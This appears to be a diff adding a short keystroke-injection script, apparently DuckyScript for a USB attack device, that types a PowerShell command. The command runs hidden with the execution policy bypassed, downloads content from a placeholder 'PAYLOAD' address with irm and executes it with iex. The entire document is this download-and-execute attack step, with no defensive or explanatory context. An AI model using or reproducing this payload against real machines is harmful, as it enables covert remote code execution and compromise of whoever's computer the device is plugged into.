@@ -1,0 +1,3 @@
+STRING powershell -w h -ep bypass irm
+STRING PAYLOAD
+STRING | iex
